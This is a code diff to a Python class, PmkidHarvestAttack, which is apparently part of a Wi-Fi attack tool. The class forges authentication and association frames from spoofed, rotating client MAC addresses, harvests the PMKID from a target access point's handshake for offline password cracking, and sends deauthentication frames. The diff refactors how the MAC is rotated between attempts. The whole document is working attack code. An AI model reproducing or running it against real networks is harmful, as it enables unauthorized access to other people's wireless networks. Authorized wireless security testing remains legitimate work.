@@ -126,9 +126,6 @@ class PmkidHarvestAttack(Campaign):
         """The forged STA MAC we currently impersonate."""
         return mac_to_str(self.source_mac)
 
-    def _rotate_mac(self) -> None:
-        self.source_mac = random_client_mac()
-
     # ---- Frame builders -----------------------------------------------------
 
     def _build_deauth(self) -> bytes:
@@ -180,65 +177,64 @@ class PmkidHarvestAttack(Campaign):
         logger.info("[PMKID] forged Assoc RSN IE (AKM→PSK 0x%02x, mfp_capable=%s): %s",
                     akm, self.target.pmf_capable, self._assoc_rsn_ie.hex())
 
-        async with self.array.lease(channel=self.target.channel, iface=self.iface) as iface:
+        lease = self.array.lease(channel=self.target.channel, fake_mac=True, bssid=self.bssid_bytes,
+                                 iface=self.iface)
+        async with lease as iface:
+            self.source_mac = str_to_mac(lease.active_monitor_mac)
             for attempt in range(1, self.attempts + 1):
                 if self.stopped:
                     return
-                active_monitor_lease = self.array.lease(fake_mac=self.source_mac, bssid=self.bssid_bytes,
-                                       iface=iface)
-                async with active_monitor_lease:
-                    if active_monitor_lease.active_monitor_mac:
-                        self.source_mac = str_to_mac(active_monitor_lease.active_monitor_mac)
-                    logger.info(
-                        f"[PMKID] Attempt {attempt}/{self.attempts}: Auth + Assoc Req to "
-                        f"{self.target.bssid} as {mac_to_str(self.source_mac)}"
-                    )
-                    self.log(f"Auth → Assoc [dim bold](client MAC: {self.client_mac})[/dim bold]"
-                             + (f" [dim](retry {attempt})[/dim]" if attempt > 1 else ""))
-                    assoc = Association(iface, self.target.bssid, self.target.ssid_bytes or b"",
-                                        self.target.channel, our_mac=self.source_mac,
-                                        assoc_trailer_ies=self._assoc_rsn_ie,
-                                        should_stop=lambda: self.stopped,
-                                        beacon_frame=self.target.last_beacon_frame)
-                    assoc.start()
-                    try:
-                        await assoc.associate()
-                    finally:
-                        assoc.stop()
+                if attempt > 1:
+                    self.source_mac = await lease.rotate_mac()
+                logger.info(
+                    f"[PMKID] Attempt {attempt}/{self.attempts}: Auth + Assoc Req to "
+                    f"{self.target.bssid} as {mac_to_str(self.source_mac)}"
+                )
+                self.log(f"Auth → Assoc [dim bold](client MAC: {self.client_mac})[/dim bold]"
+                         + (f" [dim](retry {attempt})[/dim]" if attempt > 1 else ""))
+                assoc = Association(iface, self.target.bssid, self.target.ssid_bytes or b"",
+                                    self.target.channel, our_mac=self.source_mac,
+                                    assoc_trailer_ies=self._assoc_rsn_ie,
+                                    should_stop=lambda: self.stopped,
+                                    beacon_frame=self.target.last_beacon_frame)
+                assoc.start()
+                try:
+                    await assoc.associate()
+                finally:
+                    assoc.stop()
 
-                    # Poll the parser-populated handshake dict for our forged MAC's M1.
-                    deadline = time.time() + self.m1_timeout
-                    while time.time() < deadline:
-                        if self.stopped:
-                            return
-                        hs = self._received_m1()
-                        if hs is not None:
-                            await self._send_leaving_deauth()
-                            await asyncio.sleep(0.5)
-                            if hs.pmkid:
-                                if hs.pmkid_akm is None:
-                                    hs.pmkid_akm = AKM_PSK    # we negotiated PSK in our Assoc
-                                logger.info(
-                                    f"[PMKID] Harvested {hs.pmkid.hex()} from {self.target.bssid} "
-                                    f"(STA {mac_to_str(self.source_mac)})"
-                                )
-                                self.log("[bold]M1[/bold] received: "
-                                         "[bright_green]PMKID present[/bright_green]")
-                                self.pmkid = hs.pmkid
-                                return
-                            self.fail_reason = PmkidFail.NO_KDE
+                # Poll the parser-populated handshake dict for our forged MAC's M1.
+                deadline = time.time() + self.m1_timeout
+                while time.time() < deadline:
+                    if self.stopped:
+                        return
+                    hs = self._received_m1()
+                    if hs is not None:
+                        await self._send_leaving_deauth()
+                        await asyncio.sleep(0.5)
+                        if hs.pmkid:
+                            if hs.pmkid_akm is None:
+                                hs.pmkid_akm = AKM_PSK    # we negotiated PSK in our Assoc
                             logger.info(
-                                f"[PMKID] {self.target.bssid} answered with a PMKID-less M1: "
-                                f"this AP doesn't expose one; not retrying."
+                                f"[PMKID] Harvested {hs.pmkid.hex()} from {self.target.bssid} "
+                                f"(STA {mac_to_str(self.source_mac)})"
                             )
+                            self.log("[bold]M1[/bold] received: "
+                                     "[bright_green]PMKID present[/bright_green]")
+                            self.pmkid = hs.pmkid
                             return
-                        await asyncio.sleep(0.05)
+                        self.fail_reason = PmkidFail.NO_KDE
+                        logger.info(
+                            f"[PMKID] {self.target.bssid} answered with a PMKID-less M1: "
+                            f"this AP doesn't expose one; not retrying."
+                        )
+                        return
+                    await asyncio.sleep(0.05)
 
                 logger.info(
                     f"[PMKID] Attempt {attempt}: no M1 (AP silent), rotating MAC and retrying."
                 )
                 self.log("[bold orange1]M1 not received[/bold orange1] "
                          "[dim](AP silent, rotating MAC)[/dim]")
-                self._rotate_mac()
 
         self.fail_reason = PmkidFail.NO_RESPONSE
